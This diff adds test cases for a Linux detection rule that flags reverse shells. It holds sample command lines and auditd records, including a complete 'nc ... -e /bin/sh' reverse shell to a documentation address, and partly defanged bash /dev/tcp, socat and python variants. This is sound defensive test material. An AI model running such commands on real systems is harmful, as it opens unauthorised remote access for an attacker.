@@ -1,0 +1,41 @@
+# SPDX-License-Identifier: LicenseRef-PolyForm-Strict-1.0.0
+# Copyright (c) 2026 Utsha Basak
+# Defanged: documentation addresses only, and incomplete commands that would do nothing.
+rule: PRH-LNX-003
+start: 2026-12-24T09:00:00Z
+defaults:
+  log_source: linux-proc
+  event.category: process
+  event.action: process.created
+  process.name: bash
+  host: pc01
+cases:
+  - name: a shell on a network device alerts and names the process
+    expect: {alerts: 1, entities: [{process.pid: '4242', process.name: bash}]}
+    events:
+      - {process.pid: 4242, process.command_line: 'bash -c TEST /dev/tcp/192.0.2.9/4444 TEST'}
+
+  - name: the same with other tools
+    expect: {alerts: 3}
+    events:
+      - {process.name: nc, process.command_line: 'nc 192.0.2.9 4444 -e /bin/sh'}
+      - {process.name: socat, process.command_line: 'socat TEST exec:/bin/bash TEST'}
+      - {process.name: python3, process.command_line: 'python3 -c TEST socket TEST /bin/sh TEST'}
+
+  - name: ordinary work does not alert
+    expect: {alerts: 0}
+    events:
+      - {process.name: nc, process.command_line: 'nc -zv 192.0.2.9 22'}
+      - {process.name: nc, process.command_line: 'nc -l 8080'}
+      - {process.name: ls, process.command_line: 'ls /dev/tcp'}
+      - {process.name: python3, process.command_line: 'python3 socket_server.py'}
+      - {process.command_line: 'bash -c echo ok > /dev/null'}
+      - {process.name: socat, process.command_line: 'socat TCP-LISTEN:8080,fork TCP:192.0.2.9:80'}
+
+  - name: lines of the audit log
+    expect: {alerts: 1}
+    log:
+      parser: auditd
+      lines:
+        - 'type=SYSCALL msg=audit(1798102800.123:421): arch=c000003e syscall=59 success=yes exit=0 a0=55 a1=55 a2=55 a3=8 items=2 ppid=4100 pid=4242 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts0 ses=3 comm="nc" exe="/usr/bin/nc" key=(null)'
+        - 'type=EXECVE msg=audit(1798102800.123:421): argc=5 a0="nc" a1="192.0.2.9" a2="4444" a3="-e" a4="/bin/sh"'
